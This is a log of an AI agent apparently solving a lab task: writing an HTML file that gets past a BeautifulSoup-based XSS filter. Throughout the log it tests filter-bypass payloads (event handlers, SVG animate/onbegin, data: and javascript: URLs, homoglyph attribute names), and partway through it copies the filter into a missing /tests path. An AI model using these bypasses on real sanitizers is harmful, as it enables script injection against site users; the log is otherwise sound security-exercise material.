@@ -1,0 +1,718 @@
+  ┊ 📖 preparing read_file…
+  ┊ 📖 read      /app/filter.py  0.8s
+  ┊ 📖 preparing read_file…
+  ┊ 📖 read      /app/test_outputs.py  0.8s
+
+╭─ ⚕ Hermes ───────────────────────────────────────────────────────────────────╮
+Let me also check if there's a filter.py in /tests/ as the test uses that path:
+╰──────────────────────────────────────────────────────────────────────────────╯
+  ┊ 📖 preparing read_file…
+  ┊ 📖 read      /tests/filter.py  0.4s [error]
+  ┊ 🔎 preparing search_files…
+  ┊ 🔎 find      filter.py  0.8s
+
+╭─ ⚕ Hermes ───────────────────────────────────────────────────────────────────╮
+Let me understand how BeautifulSoup parses attributes. Let me try a few approaches:
+
+╰──────────────────────────────────────────────────────────────────────────────╯
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test how BeautifulSoup handles various attributes
+tests = [
+    '<img src=x onerror=alert(1)>',
+    '<img src=x OnError=alert(1)>',
+    '<svg><animate onbegin=\"alert(1)\"></svg>',
+    '<body onload=alert(1)>',
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {test}')
+    for tag in soup.find_all(True):
+        print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test meta refresh with javascript:
+test = '<meta http-equiv=\"refresh\" content=\"0;url=javascript:alert(1)\">'
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {test}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+print(str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test SVG animate with begin attribute that can trigger JavaScript
+test = '<svg><rect id=\"r\" width=\"100\" height=\"100\"><animate attributeName=\"ry\" begin=\"0s\" dur=\"5s\" repeatCount=\"1\" /></rect></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {test}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+print(str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test various attribute edge cases
+tests = [
+    '<img src=x on error=alert(1)>',  # space in attribute name
+    '<img src=x on\nerror=alert(1)>',  # newline in attribute name
+    '<img src=x onerror\\=alert(1)>',  # escaped equals
+    '<img src=x \"onerror=alert(1)\">',  # quoted
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {repr(test)}')
+    for tag in soup.find_all(True):
+        print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test SVG begin with function call
+test = '''<svg>
+<rect id='r' width='100' height='100' fill='red'>
+<animate attributeName='ry' begin='r.click' dur='0.1s' />
+</rect>
+</svg>'''
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {test}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+print(str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test what's not filtered - portal, template, noscript
+tests = [
+    '<portal src=\"data:text/html,<script>alert(1)</script>\"></portal>',
+    '<template><script>alert(1)</script></template>',
+    '<noscript><img src=x onerror=alert(1)></noscript>',
+    '<iframe srcdoc=\"<script>alert(1)</script>\"></iframe>',
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {test[:60]}...')
+    for tag in soup.find_all(True):
+        print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test different case for script tag
+tests = [
+    '<SCRIPT>alert(1)</SCRIPT>',
+    '<script >alert(1)</script >',
+    '<Script>alert(1)</Script>',
+    '<script/xss>alert(1)</script>',
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {test}')
+    scripts = soup('script')
+    print(f'  Found {len(scripts)} script tags')
+    for s in scripts:
+        print(f'    - {s.name}: {s.attrs}')
+    # Apply filter
+    for script in soup('script'):
+        script.decompose()
+    print(f'  After filter: {str(soup)[:80]}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test SVG foreignObject
+test = '''<svg><foreignObject width=\"100\" height=\"100\">
+<body xmlns=\"http://www.w3.org/1999/xhtml\">
+<img src=x onerror=\"alert(1)\"/>
+</body>
+</foreignObject></svg>'''
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {test}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+print('Output:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+# Check if portal is filtered
+from bs4 import BeautifulSoup
+
+# Test portal
+test = '<portal src=\"data:text/html,<script>alert(1)</script>\"></portal>'
+soup = BeautifulSoup(test, 'html.parser')
+
+# Check what the filter removes
+for script in soup('script'):
+    script.decompose()
+
+for bad in ['frame', 'iframe', 'object', 'embed']:
+    for frame in soup(bad):
+        frame.decompose()
+
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test SVG with script in different namespace
+test = '''<svg xmlns=\"http://www.w3.org/2000/svg\">
+<script xmlns=\"http://www.w3.org/2000/svg\">alert(1)</script>
+</svg>'''
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+scripts = soup('script')
+print(f'Found {len(scripts)} script tags')
+for s in scripts:
+    print(f'  - {s.name}: {s.attrs}')
+# Apply filter
+for script in soup('script'):
+    script.decompose()
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test - can we bypass the 'on' filter with null byte or other chars?
+tests = [
+    '<img src=x on\u0000error=alert(1)>',  # null byte in attr name
+    '<img src=x OnError=alert(1)>',  # case difference - already tested, normalized
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {repr(test)}')
+    for tag in soup.find_all(True):
+        print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+    # Apply filter
+    for tag in soup.find_all(True):
+        for attr in list(tag.attrs):
+            if attr.startswith('on'):
+                del tag.attrs[attr]
+    print(f'After filter: {str(soup)}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test mutation XSS - noscript trick
+test = '<noscript><p title=\"</noscript><script>alert(1)</script>\">'
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+
+# Apply filter
+for script in soup('script'):
+    script.decompose()
+
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test - what about using SVG set to dynamically add an 'on' attribute?
+# The filter runs on the HTML BEFORE the browser parses it, so this won't work.
+
+# But wait - what about parsing differential?
+# What if we use something that BeautifulSoup doesn't recognize as a tag?
+
+test = '''<svg><z:script xmlns:z=\"http://www.w3.org/1999/xhtml\">alert(1)</z:script></svg>'''
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+scripts = soup('script')
+print(f'Found {len(scripts)} script tags')
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test what the full filter does with z:script
+test = '<svg><z:script xmlns:z=\"http://www.w3.org/1999/xhtml\">alert(1)</z:script></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+
+# Filter from the actual filter.py
+for script in soup('script'):
+    script.decompose()
+
+for bad in ['frame', 'iframe', 'object', 'embed']:
+    for frame in soup(bad):
+        frame.decompose()
+
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test custom element
+tests = [
+    '<script-xss>alert(1)</script-xss>',
+    '<xss>alert(1)</xss>',
+    '<script/>',
+    '<ScRiPt>alert(1)</ScRiPt>',
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    scripts = soup('script')
+    print(f'Input: {test}')
+    print(f'  Found {len(scripts)} script tags: {[s.name for s in scripts]}')
+    # Also check if any tag has the text 'alert'
+    for tag in soup.find_all(True):
+        if tag.string and 'alert' in tag.string:
+            print(f'  Tag with alert: {tag.name}')
+    print()
+"  0.2s
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -0,0 +1 @@
++<portal src="data:text/html,<script>alert(1)</script>"></portal>
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python test_outputs.py  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python test_outputs.py 2>&1  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python -c "
+import sys
+sys.path.insert(0, '/app')
+from test_outputs import test_out_html_bypasses_filter
+try:
+    test_out_html_bypasses_filter()
+    print('TEST PASSED!')
+except AssertionError as e:
+    print(f'TEST FAILED: {e}')
+except Exception as e:
+    print(f'ERROR: {e}')
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         mkdir -p /tests && cp /app/filter.py /tests/filter.py  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python -c "
+import sys
+sys.path.insert(0, '/app')
+from test_outputs import test_out_html_bypasses_filter
+try:
+    test_out_html_bypasses_filter()
+    print('TEST PASSED!')
+except AssertionError as e:
+    print(f'TEST FAILED: {e}')
+except Exception as e:
+    print(f'ERROR: {e}')
+"  5.6s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+import tempfile
+from pathlib import Path
+import subprocess
+
+# Read original out.html
+out_path = Path('/app/out.html')
+print('Original out.html:')
+print(out_path.read_text()[:200])
+
+# Create temp copy
+with tempfile.NamedTemporaryFile(mode='w', suffix='.html', delete=False) as f:
+    f.write(out_path.read_text())
+    filtered_path = Path(f.name)
+
+print(f'\nFiltered path: {filtered_path}')
+
+# Apply filter
+result = subprocess.run(
+    ['python', '/tests/filter.py', str(filtered_path)],
+    capture_output=True,
+    text=True,
+)
+
+print(f'\nFilter return code: {result.returncode}')
+print(f'Filter stderr: {result.stderr}')
+
+print(f'\nFiltered content:')
+print(filtered_path.read_text()[:500])
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test SVG animate with href
+test = '<svg><a id=\"a\" href=\"#\"><animate attributeName=\"href\" begin=\"0s\" to=\"javascript:alert(1)\" dur=\"1s\"/></a></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+# Apply filter
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test svg handler element
+test = '<svg><handler xmlns=\"http://www.w3.org/1999/xhtml\" event=\"load\">alert(1)</handler></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+scripts = soup('script')
+print(f'Found {len(scripts)} script tags')
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test svg handler element through filter
+test = '<svg><handler xmlns=\"http://www.w3.org/1999/xhtml\" event=\"load\">alert(1)</handler></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+
+# Apply full filter
+for script in soup('script'):
+    script.decompose()
+
+for bad in ['frame', 'iframe', 'object', 'embed']:
+    for frame in soup(bad):
+        frame.decompose()
+
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+
+print('After filter:', str(soup))
+"  0.2s
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -1 +1 @@
+-<portal src="data:text/html,<script>alert(1)</script>"></portal>
++<svg><handler xmlns="http://www.w3.org/1999/xhtml" event="load">alert(1)</handler></svg>
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python -c "
+import sys
+sys.path.insert(0, '/app')
+from test_outputs import test_out_html_bypasses_filter
+try:
+    test_out_html_bypasses_filter()
+    print('TEST PASSED!')
+except AssertionError as e:
+    print(f'TEST FAILED: {e}')
+except Exception as e:
+    print(f'ERROR: {e}')
+"  5.6s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test unicode trick - using Greek letter omicron instead of 'o'
+test = '<img src=x \u03bf\u03berror=alert(1)>'  # οnerror using Greek omicron
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {repr(test)}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+
+# Apply filter
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup))
+"  0.2s
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -1 +1 @@
+-<svg><handler xmlns="http://www.w3.org/1999/xhtml" event="load">alert(1)</handler></svg>
++<img src=x οnerrοr=alert(1)>
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python -c "
+import sys
+sys.path.insert(0, '/app')
+from test_outputs import test_out_html_bypasses_filter
+try:
+    test_out_html_bypasses_filter()
+    print('TEST PASSED!')
+except AssertionError as e:
+    print(f'TEST FAILED: {e}')
+except Exception as e:
+    print(f'ERROR: {e}')
+"  5.6s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test uppercase ONERROR
+test = '<img src=x ONERROR=alert(1)>'
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {test}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+
+# Apply filter
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test body background with javascript:
+test = '<body background=\"javascript:alert(1)\">test</body>'
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+"  0.2s
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -1 +1 @@
+-<img src=x οnerrοr=alert(1)>
++<body background="javascript:alert(1)">test</body>
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python -c "
+import sys
+sys.path.insert(0, '/app')
+from test_outputs import test_out_html_bypasses_filter
+try:
+    test_out_html_bypasses_filter()
+    print('TEST PASSED!')
+except AssertionError as e:
+    print(f'TEST FAILED: {e}')
+except Exception as e:
+    print(f'ERROR: {e}')
+"  5.6s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test math elements
+tests = [
+    '<math><mtext><table><mglyph><style>@import url(\"javascript:alert(1)\")</style></mglyph></table></mtext></math>',
+    '<math><mi><style>:empty { background: url(\"javascript:alert(1)\") }</style></mi></math>',
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {test[:80]}')
+    for tag in soup.find_all(True):
+        if tag.attrs:
+            print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Let me check what happens with an unusual attribute that might be interpreted as event handler
+tests = [
+    # Using data: URL in various places
+    '<object data=\"data:text/html,<script>alert(1)</script>\"></object>',
+    '<embed src=\"data:text/html,<script>alert(1)</script>\">',
+    '<iframe src=\"data:text/html,<script>alert(1)</script>\"></iframe>',
+]
+
+for test in tests:
+    soup = BeautifulSoup(test, 'html.parser')
+    print(f'Input: {test[:60]}...')
+    # Filter
+    for bad in ['frame', 'iframe', 'object', 'embed']:
+        for frame in soup(bad):
+            frame.decompose()
+    print(f'After filter: {str(soup)[:60]}')
+    print()
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Try SVG script with xlink:href
+test = '<svg><script xlink:href=\"data:,alert(1)\"></script></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+scripts = soup('script')
+print(f'Found {len(scripts)} script tags')
+for s in scripts:
+    print(f'  - {s.name}: {s.attrs}')
+
+# Apply filter
+for script in soup('script'):
+    script.decompose()
+print('After filter:', str(soup))
+"  0.2s
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -1 +1 @@
+-<body background="javascript:alert(1)">test</body>
++<svg><animate begin="0s" dur="0.001s" onbegin="alert(1)"></animate></svg>
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test attribute that contains 'on' but doesn't start with it
+test = '<img src=x x-onerror=alert(1)>'
+soup = BeautifulSoup(test, 'html.parser')
+print(f'Input: {test}')
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+
+# Apply filter
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup))
+"  0.2s
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -1 +1 @@
+-<svg><animate begin="0s" dur="0.001s" onbegin="alert(1)"></animate></svg>
++<img src=x x-onerror=alert(1)>
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python -c "
+import sys
+sys.path.insert(0, '/app')
+from test_outputs import test_out_html_bypasses_filter
+try:
+    test_out_html_bypasses_filter()
+    print('TEST PASSED!')
+except AssertionError as e:
+    print(f'TEST FAILED: {e}')
+except Exception as e:
+    print(f'ERROR: {e}')
+"  5.8s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Try SVG animate with begin attribute calling JavaScript function
+test = '<svg><rect id=\"r\"><animate attributeName=\"x\" begin=\"0s\" dur=\"1s\" to=\"100\" /></rect></svg>'
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test)
+for tag in soup.find_all(True):
+    print(f'  Tag: {tag.name}, attrs: {tag.attrs}')
+# Apply filter  
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup))
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         ls -la /tests/  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         diff /app/filter.py /tests/filter.py  0.2s
+
+╭─ ⚕ Hermes ───────────────────────────────────────────────────────────────────╮
+Wait, I haven't tried the SMIL event triggers. What about using `<svg>` with `<animate>` and `begin="0s"` to start an animation, then `onbegin` triggers the alert. This should work:
+╰──────────────────────────────────────────────────────────────────────────────╯
+  ┊ ✍️ preparing write_file…
+  ┊ ✍️  write     /app/out.html  0.6s
+  ┊ review diff
+a/out.html → b/out.html
+@@ -1 +1 @@
+-<img src=x x-onerror=alert(1)>
++<svg><animate attributeName="x" begin="0s" dur="0.001s" onbegin="alert(1)"></animate></svg>
+
+╭─ ⚕ Hermes ───────────────────────────────────────────────────────────────────╮
+Wait, I haven't tried the SMIL event triggers. What about using `<svg>` with `<animate>` and `begin="0s"` to start an animation, then `onbegin` triggers the alert. This should work:
+
+Actually this won't work because `onbegin` starts with "on". But let me try a different approach - using SVG `<use>` with xlink:href to reference an element with an id that contains JavaScript:
+
+╰──────────────────────────────────────────────────────────────────────────────╯
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# What about using SVG <use> with xlink:href to reference a hidden element?
+test = '''<svg>
+<g id=\"x\">
+<animate attributeName=\"x\" begin=\"0s\" dur=\"0.001s\" onbegin=\"alert(1)\"/>
+</g>
+<use xlink:href=\"#x\"/>
+</svg>'''
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test[:100])
+# Apply filter
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup)[:200])
+"  0.2s
+  ┊ 💻 preparing terminal…
+  ┊ 💻 $         cd /app && python3 -c "
+from bs4 import BeautifulSoup
+
+# Test SVG <use> - does it copy the event handler?
+test = '''<svg>
+<g id=\"x\">
+<rect onmouseover=\"alert(1)\" width=\"100\" height=\"100\"/>
+</g>
+<use xlink:href=\"#x\"/>
+</svg>'''
+soup = BeautifulSoup(test, 'html.parser')
+print('Input:', test[:100])
+# Apply filter  
+for tag in soup.find_all(True):
+    for attr in list(tag.attrs):
+        if attr.startswith('on'):
+            del tag.attrs[attr]
+print('After filter:', str(soup)[:200])
+"  0.2s
